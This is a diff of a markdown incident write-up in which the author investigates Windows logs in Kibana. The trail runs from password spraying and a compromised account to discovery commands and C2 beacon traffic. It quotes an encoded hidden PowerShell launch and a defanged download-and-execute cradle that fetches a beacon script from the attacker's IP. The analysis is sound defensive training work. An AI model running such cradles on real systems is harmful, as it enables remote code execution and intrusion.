@@ -19,33 +19,42 @@ I got an alert for a numerical number of attacks that happened on the window net
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/98e5522040d06960d87e1c20d689252bd049445a/image1.png)
 I looked and there were 648 logs in the set and it lasted between “June 14th 2026 8:00 pm and June 17th 6:00 pm”. I wanted to see the most amount of event codes so I looked at event.code and I started with “failed logins 4625”. 
 
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/86fa7f3186e4b9d54a272be35d7b62bb4d985566/image8.png)
+//
+
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/533317e43c5fd36d312ebd1792b718d7a5a2f0ba/image6.png)
-![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/3eec510d345e0ae1f84fd9948c36175ef071a7d2/image3.png)
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/2bfa8887ac0cfc7955a59f2ef31853c540c33bab/image11.png)
 
 
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/f809da060c38ed0cae0b7b568ce9253bc4d7266d/image2.png)
 
-![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/315dfaa88be0f774d85791c0567e73889cace40e/image4.png)
 I then looked at the “failed logins 4625” events and seen that there was one IP address that had a good amount of the events, “203(.)0(.)113(.)77”. I seen that the IP address had attempted to get into the “DC01” account 15 times in under 54 seconds. It is looking like a possible password spraying attack. 
 
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/1315dfc192ff9825c40618eaab225257c49a280e/image5.png)
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/3eec510d345e0ae1f84fd9948c36175ef071a7d2/image3.png)
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/d2c32c495a62e5d8c2671753c13351757c3e1608/image12.png)
+//
 
 I next looked at “succesful login 4624” events and saw two. I kept going with the DC01 login and saw that the same IP address had successfully login at “June 17th 9:15 am” on the “Irwin.t” account. I looked at other event codes that the DC01 had after 9:15 am and saw “process creation 4688” events. Inside the events there was few discovery commands ran such as “Whoami”, “net usr/domain”, “nltest /dclist:corp.local” and “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “
 
-![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/86fa7f3186e4b9d54a272be35d7b62bb4d985566/image8.png)
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/50e74cb47242d06a0a5a229353855c671bf2ca0a/image14.png)
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/e5a40d73fdcb50dfa7eb54d9e96ec67acee706d9/image7.png)
+//
 
 I afterwards looked for the “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “ command and was educated that is used to launch powershell with no user, hide the window and encode the data in Base64. The tool cyberchef decoded the message and presented to the screen it said “Iex(New object”.  
+
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/315dfaa88be0f774d85791c0567e73889cace40e/image4.png)
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/69c48af2b475f7ac7cc9346b0c07b2f81aea7f69/image10.png)
+//
+
 The attacker commanded that the system connect back to his IP address by using the command input “ Creating Scriptblock text: IEX (New-Object Net.WebClient).DownloadString('hxxp://203(.)0(.)113(.)77/u/beacon(.)ps1”. 
 
 
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/0728a31a191d70a1860246a4b73a6974d7b12d52/image9.png)
-![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/69c48af2b475f7ac7cc9346b0c07b2f81aea7f69/image10.png)
 I went to the successful login event for the “203(.)0(.)113(.)77” on the account of “FS01” and saw that the attacker login at “June 17th 9:22 am” on the account of “Irwin.t”. The command just after the login was the same command the “DC01” account had just ran. 
 
 
-![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/d2c32c495a62e5d8c2671753c13351757c3e1608/image12.png)
+
 I next looked in the network connection events from the FS01 account and saw that the attacker had queried and connected to his IP address “203(.)0(.)117(.)33” that was named “ync.cdn-telemetry(.)net”. 
 
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/049e66364860e787ce8e517ff5b42641b099f16b/image13.png)
